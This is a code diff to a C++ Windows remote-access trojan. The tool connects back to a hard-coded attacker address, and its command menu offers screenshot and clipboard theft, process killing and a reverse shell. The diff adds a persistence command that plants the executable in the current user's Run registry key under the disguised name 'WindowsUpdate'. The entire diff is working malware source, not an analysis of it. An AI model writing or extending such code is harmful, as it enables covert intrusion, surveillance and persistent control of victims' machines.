@@ -33,7 +33,7 @@ int main() {
     sockaddr_in serverAddr;
     serverAddr.sin_family = AF_INET;
     serverAddr.sin_port = htons(5555);
-    serverAddr.sin_addr.s_addr = inet_addr("192.168.7.24");
+    serverAddr.sin_addr.s_addr = inet_addr("192.168.7.28");
 
     if (connect(sock, (sockaddr*)&serverAddr, sizeof(serverAddr)) != 0) {
         return 1;
@@ -67,6 +67,7 @@ int main() {
     banner += reset + "screenshot [path] - Capture victim screen as BMP\r\n";
     banner += reset + "getclipboard - get the current clipboard of target user.\r\n";
     banner += reset + "kill - kill any process on the target machine using its PID. args: (int pid)\r\n";
+    banner += reset + "rg_persist - add a registery run key on the target machine.\r\n";
     banner += reset + "show cmd - List this command pannel\r\n";
     banner += reset + "exit     - Terminate the connection\r\n";
     banner += yellow + "[!] also acts as a regular reverse shell\r\n";
@@ -294,6 +295,7 @@ int main() {
             avalCommands += reset + "screenshot [path] - Capture victim screen as BMP\r\n";
             avalCommands += reset + "getclipboard - get the current clipboard of target user.\r\n";
             avalCommands += reset + "kill - kill any process on the target machine using its PID. args: (int pid)\r\n";
+            avalCommands += reset + "rg_persist - add a registery run key on the target machine.\r\n";
             avalCommands += reset + "show cmd - List this command pannel\r\n";
             avalCommands += reset + "exit     - Terminate the connection\r\n";
             avalCommands += yellow + "[!] also acts as a regular reverse shell\r\n";
@@ -465,6 +467,47 @@ int main() {
             CloseHandle(ps);
             string okMsg = "[+] Process " + to_string(intPid) + " terminated\r\n";
             send(sock, okMsg.c_str(), okMsg.length(), 0);
+            send(sock, prompt.c_str(), prompt.length(), 0);
+            continue;
+        }
+
+        if (cleanCommand == "rg_persist") {
+            char bufferEXEPath[1024];
+            string prompt = returnPrompt();
+            string eMsg = "[-] rg_persist failed.\r\n";
+            DWORD modelName = GetModuleFileNameA(NULL, bufferEXEPath, sizeof(bufferEXEPath));
+            HKEY hKey;
+            LSTATUS ecode = RegCreateKeyA(
+                HKEY_CURRENT_USER,                                         // hKey
+                "Software\\Microsoft\\Windows\\CurrentVersion\\Run",      // lpSubKey
+                &hKey                                                      // phkResult (out)
+            );
+
+            if (ecode != ERROR_SUCCESS) {
+                send(sock, eMsg.c_str(), eMsg.length(), 0);
+                send(sock, prompt.c_str(), prompt.length(), 0);
+                continue;
+            }
+
+            const char* val = bufferEXEPath;
+            LSTATUS wcode = RegSetValueExA(
+                hKey,                          // hKey from above
+                "WindowsUpdate",               // lpValueName
+                0,                             // Reserved (must be 0)
+                REG_SZ,                        // dwType
+                (const BYTE*)val,              // lpData
+                (DWORD)(strlen(val) + 1)       // cbData (include null terminator)
+            );
+
+            if (wcode != ERROR_SUCCESS) {
+                send(sock, eMsg.c_str(), eMsg.length(), 0);
+                send(sock, prompt.c_str(), prompt.length(), 0);
+                continue;
+            }
+
+            RegCloseKey(hKey);
+            eMsg = "[+] rg_persist successfully ran on the target machine.\r\n";
+            send(sock, eMsg.c_str(), eMsg.length(), 0);
             send(sock, prompt.c_str(), prompt.length(), 0);
             continue;
         }
